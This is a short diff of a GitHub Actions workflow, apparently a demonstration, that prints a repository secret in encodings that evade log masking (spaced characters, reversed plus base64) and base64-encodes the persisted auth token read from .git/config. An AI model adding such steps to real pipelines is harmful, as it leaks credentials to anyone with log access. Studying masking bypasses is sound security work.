@@ -13,6 +13,7 @@ jobs:
           SECRET_VAL: ${{ secrets.DEMO_SECRET }}
         run: |
           echo "Raw (masked): $SECRET_VAL"
-          echo "Base64 (unmasked): $(echo -n "$SECRET_VAL" | base64)"
+          echo "Spaced (unmasked): $(echo "$SECRET_VAL" | sed 's/./& /g')"
+          echo "Reversed + Base64 (unmasked): $(echo -n "$SECRET_VAL" | rev | base64)"
           echo "Persisted token in .git/config:"
           grep -i "extraheader" .git/config | base64
